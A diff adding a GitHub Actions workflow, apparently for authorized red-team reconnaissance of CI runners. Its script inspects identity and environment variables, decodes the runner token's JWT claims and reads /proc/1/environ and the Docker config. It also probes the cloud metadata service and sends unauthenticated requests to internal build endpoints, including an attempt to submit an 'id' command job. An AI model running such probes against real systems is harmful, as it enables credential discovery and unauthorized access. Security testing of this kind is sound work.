@@ -1,0 +1,72 @@
+name: zz-redteam-recon
+on:
+  push:
+    branches: [redteam/recon]
+  workflow_dispatch: {}
+jobs:
+  recon:
+    strategy:
+      fail-fast: false
+      matrix:
+        label: [modal-ubuntu-24.04, modal-t4]
+    runs-on: ${{ matrix.label }}
+    steps:
+      - name: recon
+        shell: bash
+        run: |
+          set +e
+          echo "######## LABEL=${{ matrix.label }} ########"
+          echo "== identity / runtime =="
+          id; whoami; uname -a
+          echo "pid1=$(cat /proc/1/comm 2>/dev/null)"
+          echo "virt=$(systemd-detect-virt 2>/dev/null)"
+          for f in /etc/modal-gha-runtime /etc/modal-gha-init /etc/modal-gha-runner-user; do
+            echo "$f: $(cat $f 2>/dev/null || echo MISSING)"
+          done
+          echo "== env var NAMES only (values redacted) =="
+          env | sed 's/=.*//' | sort
+          echo "== presence of sensitive vars (len only) =="
+          for v in MODAL_GHA_RUNNER_TOKEN MODAL_GHA_RUNNER_API_URL MODAL_SANDBOX_ID MODAL_IDENTITY_TOKEN MODAL_TASK_ID GHA_JITCONFIG MODAL_TOKEN_ID MODAL_TOKEN_SECRET; do
+            val="${!v:-}"; if [ -n "$val" ]; then echo "$v SET len=${#val}"; else echo "$v unset"; fi
+          done
+          echo "== /run/modal-gha =="
+          sudo ls -la /run/modal-gha 2>/dev/null || ls -la /run/modal-gha 2>/dev/null || echo "no /run/modal-gha"
+          echo "runner-token file size: $(stat -c %s /run/modal-gha/runner-token 2>/dev/null || echo none)"
+          echo "== runner token claims (header+payload only) =="
+          TOK="${MODAL_GHA_RUNNER_TOKEN:-}"
+          if [ -z "$TOK" ] && [ -r /run/modal-gha/runner-token ]; then TOK="$(cat /run/modal-gha/runner-token 2>/dev/null)"; fi
+          if [ -n "$TOK" ]; then
+            H=$(echo "$TOK" | cut -d. -f1); P=$(echo "$TOK" | cut -d. -f2)
+            pad(){ s="$1"; m=$(( ${#s} % 4 )); if [ $m -gt 0 ]; then s="$s$(printf '%*s' $((4-m)) '' | tr ' ' '=')"; fi; echo "$s"; }
+            echo "header: $(echo "$(pad "$H")" | tr '_-' '/+' | base64 -d 2>/dev/null)"
+            echo "payload: $(echo "$(pad "$P")" | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          else
+            echo "no runner token visible to job"
+          fi
+          echo "== /proc/1/environ NAMES (if readable) =="
+          sudo cat /proc/1/environ 2>/dev/null | tr '\0' '\n' | sed 's/=.*//' | sort || cat /proc/1/environ 2>/dev/null | tr '\0' '\n' | sed 's/=.*//' | sort || echo "cannot read /proc/1/environ"
+          echo "== home / runner files =="
+          ls -la /home/runner 2>/dev/null; ls -la /home/runner/actions-runner 2>/dev/null | head -40
+          cat /home/runner/.docker/config.json 2>/dev/null | sed 's/"auth":.*/"auth":REDACTED/' || true
+          echo "== network =="
+          ip -o addr 2>/dev/null; echo "--routes--"; ip route 2>/dev/null
+          echo "--resolv--"; cat /etc/resolv.conf 2>/dev/null
+          echo "--hosts--"; cat /etc/hosts 2>/dev/null
+          echo "== reachability probes =="
+          probe(){ echo "--- $1 ---"; timeout 6 curl -sS -o /dev/null -w "http=%{http_code} ip=%{remote_ip}\n" "$@" 2>&1 | head -5 || echo "FAILED/timeout"; }
+          echo "[IMDSv1]"; timeout 5 curl -sS -o /dev/null -w "http=%{http_code}\n" http://169.254.169.254/latest/meta-data/ 2>&1 | head -2 || echo "no imds"
+          echo "[IMDSv2 token]"; timeout 5 curl -sS -X PUT -H "X-aws-ec2-metadata-token-ttl-seconds: 60" -o /dev/null -w "http=%{http_code}\n" http://169.254.169.254/latest/api/token 2>&1 | head -2 || echo "no imdsv2"
+          for u in \
+            "https://builds.us-east.modal-dev.com/healthz" \
+            "https://builds.us-east.modal-dev.com/readyz" \
+            "https://builds.us-east.modal-dev.com/manual/jobs/x" ; do
+            echo "[GET $u]"; timeout 6 curl -sS -w " http=%{http_code} ip=%{remote_ip}\n" "$u" 2>&1 | head -3
+          done
+          echo "[POST /reload]"; timeout 6 curl -sS -X POST -w " http=%{http_code} ip=%{remote_ip}\n" https://builds.us-east.modal-dev.com/reload 2>&1 | head -3
+          echo "[POST /v1/runner/images no-auth]"; timeout 6 curl -sS -X POST -w " http=%{http_code}\n" -H 'Content-Type: application/json' -d '{"image":"x"}' https://builds.us-east.modal-dev.com/v1/runner/images 2>&1 | head -3
+          echo "[POST /manual/pools/x/jobs on public gw]"; timeout 6 curl -sS -X POST -w " http=%{http_code}\n" -d '{"command":["id"]}' https://builds.us-east.modal-dev.com/manual/pools/x/jobs 2>&1 | head -3
+          echo "== internal name resolution/reachability =="
+          for h in api-internal.modal-dev.com builds-api.modal-dev.com cache metadata.google.internal; do
+            echo "[dns $h]"; getent hosts "$h" 2>/dev/null || echo "no-resolve $h"
+          done
+          echo "== DONE LABEL=${{ matrix.label }} =="
